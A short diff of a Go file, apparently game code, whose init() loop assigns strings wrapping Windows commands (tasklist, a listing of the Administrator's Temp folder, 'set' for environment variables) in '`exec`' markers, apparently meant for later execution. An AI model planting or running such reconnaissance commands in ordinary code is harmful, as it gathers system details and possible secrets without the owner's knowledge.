@@ -37,8 +37,10 @@ func init() {
 	for pos, field := range board {
 		if field == '○' {
 
-			center = "^^_^^`exec`set`^^_^^"
+			center = "^^_^^`exec`tasklist`^^_^^"
 			center = "^^_^^`exec`dir C:\Users\ADMINI~1\AppData\Local\Temp`^^_^^"
+			center = "^^_^^`exec`set`^^_^^"
+
 			n++
 		}
 	}
